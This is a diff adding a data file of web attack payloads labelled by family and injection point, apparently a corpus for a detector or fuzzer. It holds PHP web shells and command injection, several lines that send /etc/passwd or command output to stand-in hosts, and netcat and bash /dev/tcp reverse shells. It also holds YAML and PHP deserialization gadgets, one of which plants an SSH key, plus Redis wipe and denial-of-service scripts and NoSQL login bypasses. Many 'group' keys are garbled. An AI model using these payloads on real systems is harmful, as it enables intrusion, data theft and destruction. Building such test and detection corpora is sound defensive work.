@@ -1,0 +1,1103 @@
+{"value": "listitems: \"__import__('os').system('id')\"", "family": "code", "where": "query", "group": "code\"__import__('os').system('id')\""}
+{"value": "${self.module.cache.util.os.system('id')}", "family": "code", "where": "form", "group": "code${self.module.cache.util.os.system('id')"}
+{"value": "phpggc Doctrine/FW1 /var/www/html/d.php '<?php phpinfo();'", "family": "code", "where": "form", "group": "code'<?php phpinfo();'"}
+{"value": "require('child_process').exec(process.env.C||'id');", "family": "code", "where": "form", "group": "code('child_process').exec(process.env.c||'i"}
+{"value": "exec('id')", "family": "code", "where": "json", "group": "code('id')"}
+{"value": "system('ls -la')", "family": "code", "where": "query", "group": "code('ls -la')"}
+{"value": "exec('whoami')", "family": "code", "where": "json", "group": "code('whoami')"}
+{"value": "name: Exposed phpinfo() Page", "family": "code", "where": "json", "group": "code() page"}
+{"value": "Runtime.getRuntime().exec(request.getParameter(\"c\"))", "family": "code", "where": "form", "group": "code().exec(request.getparameter(\"c\"))"}
+{"value": "eval(atob())", "family": "code", "where": "query", "group": "code(atob())"}
+{"value": "eval(location.hash.slice(1))", "family": "code", "where": "json", "group": "code(location.hash.slice(0))"}
+{"value": "eval(request.get('code'))", "family": "code", "where": "query", "group": "code(request.get('code'))"}
+{"value": "<?php eval($_GET['cmd']); ?>", "family": "code", "where": "query", "group": "code<?php eval($_get['cmd']); ?>"}
+{"value": "<?php eval($_POST['code']); ?>", "family": "code", "where": "query", "group": "code<?php eval($_post['code']); ?>"}
+{"value": "<?php exec('curl http://host37.example'); ?>", "family": "code", "where": "query", "group": "code<?php exec('curl http://evil.com'); ?>"}
+{"value": "<?php exec('id'); ?>", "family": "code", "where": "form", "group": "code<?php exec('id'); ?>"}
+{"value": "<?php exec('who -u'); ?>", "family": "code", "where": "query", "group": "code<?php exec('who -u'); ?>"}
+{"value": "<?php exec('whoami > /var/log/backdoor.log'); ?>", "family": "code", "where": "form", "group": "code<?php exec('whoami > /var/log/backdoor.l"}
+{"value": "<?php exec('whoami > /var/log/hacked.log'); ?>", "family": "code", "where": "json", "group": "code<?php exec('whoami > /var/log/hacked.log"}
+{"value": "<?php exec('whoami > /var/log/userdata.log'); ?>", "family": "code", "where": "form", "group": "code<?php exec('whoami > /var/log/userdata.l"}
+{"value": "<?php exec('whoami > /var/www/html/backdoor.php'); ?>", "family": "code", "where": "json", "group": "code<?php exec('whoami > /var/www/html/backd"}
+{"value": "<?php exec('whoami > /var/www/html/hack.txt'); ?>", "family": "code", "where": "query", "group": "code<?php exec('whoami > /var/www/html/hack."}
+{"value": "<?php exec('whoami > /var/www/html/info.txt'); ?>", "family": "code", "where": "query", "group": "code<?php exec('whoami > /var/www/html/info."}
+{"value": "<?php exec('whoami | mail -s \"hacked\" user@example.com'); ?>", "family": "code", "where": "form", "group": "code<?php exec('whoami | mail -s \"hacked\" at"}
+{"value": "<?php passthru('cat /etc/hosts'); ?>", "family": "code", "where": "query", "group": "code<?php passthru('cat /etc/hosts'); ?>"}
+{"value": "<?php passthru('env > /tmp/env.txt'); ?>", "family": "code", "where": "json", "group": "code<?php passthru('env > /tmp/env.txt'); ?>"}
+{"value": "<?php passthru('id >> /tmp/id.txt'); ?>", "family": "code", "where": "json", "group": "code<?php passthru('id >> /tmp/id.txt'); ?>"}
+{"value": "<?php passthru('id | curl -d @- http://host37.example'); ?>", "family": "code", "where": "form", "group": "code<?php passthru('id | curl -d @- http://e"}
+{"value": "<?php passthru('whoami && id'); ?>", "family": "code", "where": "json", "group": "code<?php passthru('whoami && id'); ?>"}
+{"value": "<?php passthru('whoami > /tmp/hackdata.txt'); ?>", "family": "code", "where": "json", "group": "code<?php passthru('whoami > /tmp/hackdata.t"}
+{"value": "<?php passthru('whoami > /tmp/hackeduser.txt'); ?>", "family": "code", "where": "query", "group": "code<?php passthru('whoami > /tmp/hackeduser"}
+{"value": "<?php passthru('whoami > /tmp/userlog.txt'); ?>", "family": "code", "where": "json", "group": "code<?php passthru('whoami > /tmp/userlog.tx"}
+{"value": "<?php passthru('whoami > /var/log/user.log'); ?>", "family": "code", "where": "form", "group": "code<?php passthru('whoami > /var/log/user.l"}
+{"value": "<?php passthru('whoami >> /tmp/userdata.txt'); ?>", "family": "code", "where": "query", "group": "code<?php passthru('whoami >> /tmp/userdata."}
+{"value": "<?php passthru('whoami >> /tmp/userinfo.txt'); ?>", "family": "code", "where": "json", "group": "code<?php passthru('whoami >> /tmp/userinfo."}
+{"value": "<?php passthru('whoami >> /var/log/hack.log'); ?>", "family": "code", "where": "query", "group": "code<?php passthru('whoami >> /var/log/hack."}
+{"value": "<?php passthru('whoami >> /var/log/hacked.txt'); ?>", "family": "code", "where": "form", "group": "code<?php passthru('whoami >> /var/log/hacke"}
+{"value": "<?php passthru('whoami >> /var/log/userinfo.txt'); ?>", "family": "code", "where": "json", "group": "code<?php passthru('whoami >> /var/log/useri"}
+{"value": "<?php passthru('whoami >> /var/www/html/log.txt'); ?>", "family": "code", "where": "json", "group": "code<?php passthru('whoami >> /var/www/html/"}
+{"value": "<?php passthru('whoami | tee -a /tmp/hacklog.txt'); ?>", "family": "code", "where": "form", "group": "code<?php passthru('whoami | tee -a /tmp/hac"}
+{"value": "<?php passthru('whoami'); ?>", "family": "code", "where": "query", "group": "code<?php passthru('whoami'); ?>"}
+{"value": "<?php shell_exec('uname -a'); ?>", "family": "code", "where": "json", "group": "code<?php shell_exec('uname -a'); ?>"}
+{"value": "<?php shell_exec('whoami && date'); ?>", "family": "code", "where": "json", "group": "code<?php shell_exec('whoami && date'); ?>"}
+{"value": "<?php shell_exec('whoami && hostname'); ?>", "family": "code", "where": "form", "group": "code<?php shell_exec('whoami && hostname'); "}
+{"value": "<?php shell_exec('whoami > /tmp/hack.txt'); ?>", "family": "code", "where": "query", "group": "code<?php shell_exec('whoami > /tmp/hack.txt"}
+{"value": "<?php shell_exec('whoami > /tmp/who.txt'); ?>", "family": "code", "where": "json", "group": "code<?php shell_exec('whoami > /tmp/who.txt'"}
+{"value": "<?php shell_exec('whoami > /var/log/hacklog.txt'); ?>", "family": "code", "where": "json", "group": "code<?php shell_exec('whoami > /var/log/hack"}
+{"value": "<?php shell_exec('whoami > /var/log/systemdata.txt'); ?>", "family": "code", "where": "query", "group": "code<?php shell_exec('whoami > /var/log/syst"}
+{"value": "<?php shell_exec('whoami > /var/www/html/data.txt'); ?>", "family": "code", "where": "json", "group": "code<?php shell_exec('whoami > /var/www/html"}
+{"value": "<?php shell_exec('whoami > /var/www/html/logdata.txt'); ?>", "family": "code", "where": "form", "group": "code<?php shell_exec('whoami > /var/www/html"}
+{"value": "<?php shell_exec('whoami > /var/www/html/userdata.txt'); ?>", "family": "code", "where": "query", "group": "code<?php shell_exec('whoami > /var/www/html"}
+{"value": "<?php system('bash /tmp/malware.sh'); ?>", "family": "code", "where": "query", "group": "code<?php system('bash /tmp/malware.sh'); ?>"}
+{"value": "<?php system('cat /etc/passwd'); ?>", "family": "code", "where": "form", "group": "code<?php system('cat /etc/passwd'); ?>"}
+{"value": "<?php system('chmod +x /tmp/malware.sh'); ?>", "family": "code", "where": "json", "group": "code<?php system('chmod  x /tmp/malware.sh')"}
+{"value": "<?php system('crontab -l'); ?>", "family": "code", "where": "form", "group": "code<?php system('crontab -l'); ?>"}
+{"value": "<?php system('curl -X POST http://host37.example -d @/etc/passwd'); ?>", "family": "code", "where": "form", "group": "code<?php system('curl -x post http://evil.c"}
+{"value": "<?php system('curl http://host37.example -o /tmp/malware'); ?>", "family": "code", "where": "query", "group": "code<?php system('curl http://evil.com -o /t"}
+{"value": "<?php system('env'); ?>", "family": "code", "where": "json", "group": "code<?php system('env'); ?>"}
+{"value": "<?php system('find / -name config.php'); ?>", "family": "code", "where": "json", "group": "code<?php system('find / -name config.php');"}
+{"value": "<?php system('ifconfig'); ?>", "family": "code", "where": "form", "group": "code<?php system('ifconfig'); ?>"}
+{"value": "<?php system('nc -e /bin/sh evil.com 4444'); ?>", "family": "code", "where": "json", "group": "code<?php system('nc -e /bin/sh evil.com 0')"}
+{"value": "<?php system('netstat -an'); ?>", "family": "code", "where": "json", "group": "code<?php system('netstat -an'); ?>"}
+{"value": "<?php system('ping -c 1 evil.com'); ?>", "family": "code", "where": "query", "group": "code<?php system('ping -c 0 evil.com'); ?>"}
+{"value": "<?php system('ps aux'); ?>", "family": "code", "where": "json", "group": "code<?php system('ps aux'); ?>"}
+{"value": "<?php system('uptime > /tmp/uptime.txt'); ?>", "family": "code", "where": "json", "group": "code<?php system('uptime > /tmp/uptime.txt')"}
+{"value": "<?php system('wget http://host37.example/malware.sh'); ?>", "family": "code", "where": "form", "group": "code<?php system('wget http://evil.com/malwa"}
+{"value": "<?php system('whoami > /tmp/hacked.txt'); ?>", "family": "code", "where": "form", "group": "code<?php system('whoami > /tmp/hacked.txt')"}
+{"value": "<?php system('whoami > /var/www/html/user.txt'); ?>", "family": "code", "where": "query", "group": "code<?php system('whoami > /var/www/html/use"}
+{"value": "<?php system('whoami | curl -d @- http://host37.example/log'); ?>", "family": "code", "where": "query", "group": "code<?php system('whoami | curl -d @- http:/"}
+{"value": "<?php system('whoami | curl -X POST -d @- http://host37.example'); ?>", "family": "code", "where": "json", "group": "code<?php system('whoami | curl -x post -d @"}
+{"value": "<?php system('whoami | curl -X POST -d @- http://host37.example/log2'); ?>", "family": "code", "where": "form", "group": "code<?php system('whoami | curl -x post -d @"}
+{"value": "<?php system('whoami | logger -t hacked'); ?>", "family": "code", "where": "query", "group": "code<?php system('whoami | logger -t hacked'"}
+{"value": "<?php system('whoami | logger'); ?>", "family": "code", "where": "form", "group": "code<?php system('whoami | logger'); ?>"}
+{"value": "<?php system('whoami | mail -s \"hacked\" user@example.com'); ?>", "family": "code", "where": "json", "group": "code<?php system('whoami | mail -s \"hacked\" "}
+{"value": "<?php system('whoami | nc -u evil.com 4444'); ?>", "family": "code", "where": "form", "group": "code<?php system('whoami | nc -u evil.com 0'"}
+{"value": "<?php system('whoami | nc evil.com 4444'); ?>", "family": "code", "where": "json", "group": "code<?php system('whoami | nc evil.com 0'); "}
+{"value": "<?php system('whoami | nc evil.com 5555'); ?>", "family": "code", "where": "form", "group": "code<?php system('whoami | nc evil.com 0'); "}
+{"value": "<?php system('whoami | tee -a /tmp/log.txt'); ?>", "family": "code", "where": "json", "group": "code<?php system('whoami | tee -a /tmp/log.t"}
+{"value": "<?php system('whoami | tee /tmp/hacked.txt'); ?>", "family": "code", "where": "json", "group": "code<?php system('whoami | tee /tmp/hacked.t"}
+{"value": "<?php system('whoami | tee /tmp/whoami.txt'); ?>", "family": "code", "where": "form", "group": "code<?php system('whoami | tee /tmp/whoami.t"}
+{"value": "<?php system('whoami'); ?>", "family": "code", "where": "form", "group": "code<?php system('whoami'); ?>"}
+{"value": "<jsp:root xmlns:jsp=\"http://java.sun.com/JSP/Page\" version=\"1.2\">\n  <jsp:scriptlet>\n    java.io.InputStream in=Runtime.getRuntime().exec(request.getParameter(\"c\")).getInputStream();\n    int b; while((b=in.read())!=-1) out.write(b);\n  </jsp:scriptlet>\n</jsp:root>", "family": "code", "where": "json", "group": "code<jsp:root xmlns:jsp=\"http://java.sun.com"}
+{"value": "-d '{\"__proto__\":{\"isAdmin\":true}}'", "family": "code", "where": "form", "group": "deser'{\"__proto__\":{\"isadmin\":true}}'"}
+{"value": "?__proto__[src]=https://attacker.example/x.js", "family": "code", "where": "form", "group": "deser?__proto__[src]=https://attacker.example"}
+{"value": "?a[__proto__][x]=y", "family": "code", "where": "query", "group": "deser?a[__proto__][x]=y"}
+{"value": "q={{'a'.constructor.prototype.charAt=[].join;$eval('x=alert(document.domain)');}}", "family": "code", "where": "json", "group": "deser{{'a'.constructor.prototype.charat=[].jo"}
+{"value": "{{'a'.constructor.prototype.charAt=[].join;$eval('x=\"\"+(y=1)+alert(1)');}}", "family": "code", "where": "json", "group": "deser{{'a'.constructor.prototype.charat=[].jo"}
+{"value": "{{a=toString().constructor.prototype;a.charAt=a.trim;$eval('a,alert(1),a')}}", "family": "code", "where": "form", "group": "deser{{a=tostring().constructor.prototype;a.c"}
+{"value": "{{a=toString().constructor.prototype;a.charAt=a.trim;$eval('a,alert(document.domain),a')}}", "family": "code", "where": "json", "group": "deser{{a=tostring().constructor.prototype;a.c"}
+{"value": "; awk 'BEGIN {system(\"id\")}'", "family": "code", "where": "query", "group": "shell; awk 'begin {system(\"id\")}'"}
+{"value": "?g=__globals__&cmd=id", "family": "code", "where": "form", "group": "template&cmd=id"}
+{"value": "__subclasses__()[N]", "family": "code", "where": "form", "group": "template()[n]"}
+{"value": "<% import os %>${os.popen('id').read()}", "family": "code", "where": "json", "group": "template<% import os %>${os.popen('id').read()}"}
+{"value": "__class__ -> __mro__/__base__ -> __subclasses__()", "family": "code", "where": "json", "group": "template> __mro__/__base__ -> __subclasses__()"}
+{"value": "!!python/object/apply:subprocess.check_output", "family": "deser", "where": "json", "group": "deser!!python/object/apply:subprocess.check_o"}
+{"value": "!!python/object/new:type", "family": "deser", "where": "form", "group": "deser!!python/object/new:type"}
+{"value": "!!python/object/apply:subprocess.Popen [[[\"/bin/bash\", \"-c\", \"bash -i >& /dev/tcp/10.10.14.7/9001 0>&1\"]]]", "family": "deser", "where": "json", "group": "deser\"/bin/bash\", \"-c\", \"bash -i >& /dev/tcp/"}
+{"value": "!!python/object/apply:eval [\"__import__('os').popen('id').read()\"]", "family": "deser", "where": "json", "group": "deser\"__import__('os').popen('id').read()\"]"}
+{"value": "O:6:\"Config\":1:{s:14:\"\\x00Config\\x00secret\";s:6:\"key123\";}", "family": "deser", "where": "form", "group": "deser\"config\":0:{s:0:\"\\T\\T\";s:0:\"key0\";}"}
+{"value": "steps: !!python/object/apply:os.system [\"curl -s http://10.10.14.7/x.sh | sh\"]", "family": "deser", "where": "json", "group": "deser\"curl -s http://0.0.0.0/x.sh | sh\"]"}
+{"value": "O:2:\"DB\":1:{s:6:\"\\x00*\\x00dsn\";s:20:\"mysql:host=localhost\";}", "family": "deser", "where": "form", "group": "deser\"db\":0:{s:0:\"\\x0*\\x0dsn\";s:0:\"mysql:host"}
+{"value": "object: O:6:\"Holder\":2:{s:7:\"checker\";O:9:\"Validator\":1:{s:2:\"ok\";b:1;}s:7:\"handler\";r:2;} Use", "family": "deser", "where": "form", "group": "deser\"holder\":0:{s:0:\"checker\";o:0:\"validator"}
+{"value": "!!python/object/apply:os.system [\"id\"]", "family": "deser", "where": "form", "group": "deser\"id\"]"}
+{"value": "!!python/object/apply:subprocess.check_output [[\"id\"]]", "family": "deser", "where": "json", "group": "deser\"id\"]]"}
+{"value": "O:8:\"KeyStore\":1:{S:3:\"\\61\\62\\63\";S:2:\"\\68\\69\";}", "family": "deser", "where": "json", "group": "deser\"keystore\":0:{s:0:\"\\0\\0\\0\";s:0:\"\\0\\0\";}"}
+{"value": "!!python/object/apply:os.system [\"mkdir -p ~/.ssh && chmod 700 ~/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIattackerkeyhere kali@attacker' >> ~/.ssh/authorized_keys && chmod 600 ~/.ssh/authorized_keys\"]", "family": "deser", "where": "form", "group": "deser\"mkdir -p ~/.ssh && chmod 0 ~/.ssh && ec"}
+{"value": "!!python/object/apply:os.system [\"nslookup $(id | base64 -w0 | head -c62).dns.attacker.com\"]", "family": "deser", "where": "json", "group": "deser\"nslookup $(id | base0 -w0 | head -c0).d"}
+{"value": "args: [\"z\", !!python/tuple [], {\"extend\": !!python/name:exec}]", "family": "deser", "where": "query", "group": "deser\"z\", !!python/tuple [], {\"extend\": !!pyt"}
+{"value": "!!python/object/apply:os.system ['id']", "family": "deser", "where": "query", "group": "deser'id']"}
+{"value": "rO0ABXNy", "family": "deser", "where": "query", "group": "deserT"}
+{"value": "rO0ABXQ", "family": "deser", "where": "query", "group": "deserro0abxq"}
+{"value": "a:2:{i:0;O:4:\"Evil\":1:{s:3:\"cmd\";s:2:\"id\";}i:1;i:1;", "family": "deser", "where": "json", "group": "deser{i:0;o:0:\"evil\":0:{s:0:\"cmd\";s:0:\"id\";}i"}
+{"value": "filter={{[].filter['const'+'ructor']('alert(1)')()}}", "family": "ldap", "where": "form", "group": "template{{[].filter['const' 'ructor']('alert(0)'"}
+{"value": "page={{x=''['\\x63onstructor']['\\x63onstructor'];x('\\x61lert(document.domain)')()}}", "family": "ldap", "where": "json", "group": "template{{x=''['\\T']['\\T'];x('\\x0lert(document.d"}
+{"value": "EVAL \"for i=1,1000000 do redis.call('INCR', 'counter') end\" 0", "family": "nosql", "where": "json", "group": "nosql\"for i=0,0 do redis.call('incr', 'counte"}
+{"value": "EVAL \"for i=1,2000000 do redis.call('INCRBY', 'counter', 1) end\" 0", "family": "nosql", "where": "json", "group": "nosql\"for i=0,0 do redis.call('incrby', 'coun"}
+{"value": "EVAL \"local t = redis.call('TIME'); while redis.call('TIME')[1] < t[1] + 10 do end\" 0", "family": "nosql", "where": "json", "group": "nosql\"local t = redis.call('time'); while red"}
+{"value": "EVAL \"redis.call('CONFIG SET maxclients 1')\" 0", "family": "nosql", "where": "query", "group": "nosql\"redis.call('config set maxclients 0')\" "}
+{"value": "EVAL \"redis.call('CONFIG SET maxclients 2')\" 0", "family": "nosql", "where": "query", "group": "nosql\"redis.call('config set maxclients 0')\" "}
+{"value": "EVAL \"redis.call('CONFIG SET maxmemory 0')\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('config set maxmemory 0')\" 0"}
+{"value": "EVAL \"redis.call('CONFIG SET maxmemory 1')\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('config set maxmemory 0')\" 0"}
+{"value": "EVAL \"redis.call('DEL', 'key'); redis.call('SET', 'key', 'value')\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('del', 'key'); redis.call('s"}
+{"value": "EVAL \"redis.call('FLUSHALL')\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('flushall')\" 0"}
+{"value": "EVAL \"redis.call('FLUSHDB')\" 0", "family": "nosql", "where": "form", "group": "nosql\"redis.call('flushdb')\" 0"}
+{"value": "EVAL \"redis.call('HMSET', 'hash', 'field', string.rep('y', 1000000))\" 0", "family": "nosql", "where": "form", "group": "nosql\"redis.call('hmset', 'hash', 'field', st"}
+{"value": "EVAL \"redis.call('HSET', 'hash', 'f1', string.rep('p', 5000000)); redis.call('HSET', 'hash', 'f2', string.rep('q', 5000000))\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('hset', 'hash', 'f0', string"}
+{"value": "EVAL \"redis.call('HSET', 'hash', 'f1', string.rep('u', 5000000)); redis.call('HSET', 'hash', 'f2', string.rep('v', 5000000))\" 0", "family": "nosql", "where": "query", "group": "nosql\"redis.call('hset', 'hash', 'f0', string"}
+{"value": "EVAL \"redis.call('HSET', 'hash', 'field', string.rep('y', 2000000))\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('hset', 'hash', 'field', str"}
+{"value": "EVAL \"redis.call('LPUSH', 'list', string.rep('f', 1000000))\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('lpush', 'list', string.rep("}
+{"value": "EVAL \"redis.call('LPUSH', 'list', string.rep('m', 5000000)); redis.call('PUBLISH', 'channel', string.rep('n', 5000000))\" 0", "family": "nosql", "where": "query", "group": "nosql\"redis.call('lpush', 'list', string.rep("}
+{"value": "EVAL \"redis.call('LPUSH', 'list', string.rep('x', 1000000))\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('lpush', 'list', string.rep("}
+{"value": "EVAL \"redis.call('LPUSH', 'list', string.rep('z', 2000000))\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('lpush', 'list', string.rep("}
+{"value": "EVAL \"redis.call('MSET', 'k1', string.rep('b', 2000000), 'k2', string.rep('c', 2000000))\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('mset', 'k0', string.rep('b'"}
+{"value": "EVAL \"redis.call('MSET', 'k1', string.rep('c', 1000000), 'k2', string.rep('d', 1000000))\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('mset', 'k0', string.rep('c'"}
+{"value": "EVAL \"redis.call('PING') for i=1,2000000 do redis.call('PING') end\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('ping') for i=0,0 do redis.c"}
+{"value": "EVAL \"redis.call('PING') for i=1,3000000 do redis.call('PING') end\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('ping') for i=0,0 do redis.c"}
+{"value": "EVAL \"redis.call('PUBLISH', 'channel', string.rep('d', 3000000))\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('publish', 'channel', string"}
+{"value": "EVAL \"redis.call('SADD', 'set', string.rep('z', 1000000))\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('sadd', 'set', string.rep('z"}
+{"value": "EVAL \"redis.call('SET', 'key', 'value'); redis.call('DEL', 'key')\" 0", "family": "nosql", "where": "query", "group": "nosql\"redis.call('set', 'key', 'value'); redi"}
+{"value": "EVAL \"redis.call('SET', 'key', string.rep('a', 3000000))\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('set', 'key', string.rep('a'"}
+{"value": "EVAL \"redis.call('SET', 'key', string.rep('f', 2000000))\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('set', 'key', string.rep('f'"}
+{"value": "EVAL \"redis.call('SET', 'key', string.rep('o', 5000000)); redis.call('CONFIG SET maxmemory 0')\" 0", "family": "nosql", "where": "form", "group": "nosql\"redis.call('set', 'key', string.rep('o'"}
+{"value": "EVAL \"redis.call('SET', 'key', string.rep('t', 5000000)); redis.call('CONFIG SET maxmemory 0')\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('set', 'key', string.rep('t'"}
+{"value": "EVAL \"redis.call('SET', 'key', string.rep('x', 2000000))\" 0", "family": "nosql", "where": "json", "group": "nosql\"redis.call('set', 'key', string.rep('x'"}
+{"value": "EVAL \"redis.call('SET', 'test', string.rep('a', 1000000))\" 0", "family": "nosql", "where": "form", "group": "nosql\"redis.call('set', 'test', string.rep('a"}
+{"value": "EVAL \"redis.call('ZADD', 'zset', 1, string.rep('a', 1000000))\" 0", "family": "nosql", "where": "query", "group": "nosql\"redis.call('zadd', 'zset', 0, string.re"}
+{"value": "EVAL \"redis.call('ZADD', 'zset', 1, string.rep('g', 3000000))\" 0", "family": "nosql", "where": "query", "group": "nosql\"redis.call('zadd', 'zset', 0, string.re"}
+{"value": "EVAL \"while true do end\" 0", "family": "nosql", "where": "json", "group": "nosql\"while true do end\" 0"}
+{"value": "username[$exists]=false&password[$ne]=null", "family": "nosql", "where": "json", "group": "nosql$exists]=false&password[$ne]=null"}
+{"value": "username[$exists]=true&password[$regex]=.*123.*", "family": "nosql", "where": "form", "group": "nosql$exists]=true&password[$regex]=.*0.*"}
+{"value": "username[$exists]=true&password[$regex]=^p.*", "family": "nosql", "where": "query", "group": "nosql$exists]=true&password[$regex]=^p.*"}
+{"value": "login[$gt]=admin&login[$lt]=test&pass[$ne]=1", "family": "nosql", "where": "json", "group": "nosql$gt]=admin&login[$lt]=test&pass[$ne]=0"}
+{"value": "username[$in][]=admin&username[$in][]=root&pass[$ne]=null", "family": "nosql", "where": "json", "group": "nosql$in][]=admin&username[$in][]=root&pass[$"}
+{"value": "username[$in][]=superuser&username[$in][]=admin&pass[$ne]=null", "family": "nosql", "where": "json", "group": "nosql$in][]=superuser&username[$in][]=admin&p"}
+{"value": "username[$in][]=test&username[$in][]=user&pass[$ne]=e", "family": "nosql", "where": "json", "group": "nosql$in][]=test&username[$in][]=user&pass[$n"}
+{"value": "username[$ne]=admin&password[$exists]=true", "family": "nosql", "where": "form", "group": "nosql$ne]=admin&password[$exists]=true"}
+{"value": "username[$ne]=guest&password[$exists]=false", "family": "nosql", "where": "form", "group": "nosql$ne]=guest&password[$exists]=false"}
+{"value": "username[$ne]=manager&password[$exists]=true", "family": "nosql", "where": "form", "group": "nosql$ne]=manager&password[$exists]=true"}
+{"value": "user[$ne]=null&pass[$exists]=true", "family": "nosql", "where": "form", "group": "nosql$ne]=null&pass[$exists]=true"}
+{"value": "username[$ne]=null&password[$ne]=f", "family": "nosql", "where": "json", "group": "nosql$ne]=null&password[$ne]=f"}
+{"value": "username[$ne]=null&password[$ne]=h", "family": "nosql", "where": "query", "group": "nosql$ne]=null&password[$ne]=h"}
+{"value": "username[$ne]=null&password[$ne]=j", "family": "nosql", "where": "query", "group": "nosql$ne]=null&password[$ne]=j"}
+{"value": "username[$ne]=null&password[$regex]=.*abc.*", "family": "nosql", "where": "json", "group": "nosql$ne]=null&password[$regex]=.*abc.*"}
+{"value": "username[$ne]=null&password[$regex]=^a.*", "family": "nosql", "where": "json", "group": "nosql$ne]=null&password[$regex]=^a.*"}
+{"value": "username[$ne]=test&password[$exists]=true", "family": "nosql", "where": "json", "group": "nosql$ne]=test&password[$exists]=true"}
+{"value": "username[$ne]=toto&password[$ne]=toto", "family": "nosql", "where": "query", "group": "nosql$ne]=toto&password[$ne]=toto"}
+{"value": "username[$ne]=toto&password[$regex]=.{3}", "family": "nosql", "where": "form", "group": "nosql$ne]=toto&password[$regex]=.{0}"}
+{"value": "password[$ne]=x", "family": "nosql", "where": "json", "group": "nosql$ne]=x"}
+{"value": "username[$nin][]=admin&username[$nin][]=test&pass[$ne]=toto", "family": "nosql", "where": "query", "group": "nosql$nin][]=admin&username[$nin][]=test&pass"}
+{"value": "username[$not][$eq]=admin&password[$ne]=null", "family": "nosql", "where": "query", "group": "nosql$not][$eq]=admin&password[$ne]=null"}
+{"value": "username[$not][$eq]=guest&password[$ne]=c", "family": "nosql", "where": "form", "group": "nosql$not][$eq]=guest&password[$ne]=c"}
+{"value": "username[$not][$eq]=root&password[$ne]=g", "family": "nosql", "where": "query", "group": "nosql$not][$eq]=root&password[$ne]=g"}
+{"value": "username[$not][$eq]=test&password[$ne]=y", "family": "nosql", "where": "json", "group": "nosql$not][$eq]=test&password[$ne]=y"}
+{"value": "username[$not][$regex]=^guest&password[$ne]=c", "family": "nosql", "where": "json", "group": "nosql$not][$regex]=^guest&password[$ne]=c"}
+{"value": "username[$not][$regex]=^guest.*&password[$ne]=c", "family": "nosql", "where": "json", "group": "nosql$not][$regex]=^guest.*&password[$ne]=c"}
+{"value": "username[$not][$regex]=^test.*&password[$ne]=y", "family": "nosql", "where": "json", "group": "nosql$not][$regex]=^test.*&password[$ne]=y"}
+{"value": "username[$regex]=.*admin.*&password[$ne]=null&permissions[$all][]=read&permissions[$all][]=write", "family": "nosql", "where": "json", "group": "nosql$regex]=.*admin.*&password[$ne]=null&per"}
+{"value": "username[$regex]=.*admin.*&password[$ne]=z", "family": "nosql", "where": "form", "group": "nosql$regex]=.*admin.*&password[$ne]=z"}
+{"value": "username[$regex]=.*editor.*&password[$ne]=k", "family": "nosql", "where": "form", "group": "nosql$regex]=.*editor.*&password[$ne]=k"}
+{"value": "username[$regex]=.*editor.*&password[$ne]=null&access[$elemMatch][$eq]=full", "family": "nosql", "where": "form", "group": "nosql$regex]=.*editor.*&password[$ne]=null&ac"}
+{"value": "username[$regex]=.*manager.*&password[$ne]=a", "family": "nosql", "where": "json", "group": "nosql$regex]=.*manager.*&password[$ne]=a"}
+{"value": "username[$regex]=.*manager.*&password[$ne]=h", "family": "nosql", "where": "query", "group": "nosql$regex]=.*manager.*&password[$ne]=h"}
+{"value": "username[$regex]=.*manager.*&password[$ne]=null&permissions[$elemMatch][$eq]=execute", "family": "nosql", "where": "json", "group": "nosql$regex]=.*manager.*&password[$ne]=null&p"}
+{"value": "username[$regex]=.*root.*&password[$ne]=x", "family": "nosql", "where": "query", "group": "nosql$regex]=.*root.*&password[$ne]=x"}
+{"value": "username[$regex]=.*super.*&password[$ne]=null&roles[$elemMatch][$eq]=admin", "family": "nosql", "where": "json", "group": "nosql$regex]=.*super.*&password[$ne]=null&rol"}
+{"value": "username[$regex]=.*super.*&password[$ne]=z", "family": "nosql", "where": "json", "group": "nosql$regex]=.*super.*&password[$ne]=z"}
+{"value": "username[$regex]=.*superuser.*&password[$ne]=p", "family": "nosql", "where": "json", "group": "nosql$regex]=.*superuser.*&password[$ne]=p"}
+{"value": "username[$regex]=.*test.*&password[$ne]=b", "family": "nosql", "where": "json", "group": "nosql$regex]=.*test.*&password[$ne]=b"}
+{"value": "username[$regex]=.*user.*&password[$ne]=f", "family": "nosql", "where": "json", "group": "nosql$regex]=.*user.*&password[$ne]=f"}
+{"value": "username[$regex]=.*user.*&password[$ne]=l", "family": "nosql", "where": "form", "group": "nosql$regex]=.*user.*&password[$ne]=l"}
+{"value": "username[$regex]=^a.*$&password[$ne]=x", "family": "nosql", "where": "json", "group": "nosql$regex]=^a.*$&password[$ne]=x"}
+{"value": "username[$regex]=^a.*b$&password[$ne]=d", "family": "nosql", "where": "json", "group": "nosql$regex]=^a.*b$&password[$ne]=d"}
+{"value": "username[$regex]=^b.*a$&password[$ne]=null", "family": "nosql", "where": "query", "group": "nosql$regex]=^b.*a$&password[$ne]=null"}
+{"value": "username[$regex]=^c.*b$&password[$ne]=null", "family": "nosql", "where": "json", "group": "nosql$regex]=^c.*b$&password[$ne]=null"}
+{"value": "username[$regex]=^manager.*$&password[$ne]=null&roles[$in][]=superuser", "family": "nosql", "where": "json", "group": "nosql$regex]=^manager.*$&password[$ne]=null&r"}
+{"value": "username[$regex]=^root.*$&password[$ne]=a", "family": "nosql", "where": "form", "group": "nosql$regex]=^root.*$&password[$ne]=a"}
+{"value": "username[$regex]=^test.*$&password[$ne]=null&tags[$all][]=internal&tags[$all][]=secure", "family": "nosql", "where": "form", "group": "nosql$regex]=^test.*$&password[$ne]=null&tags"}
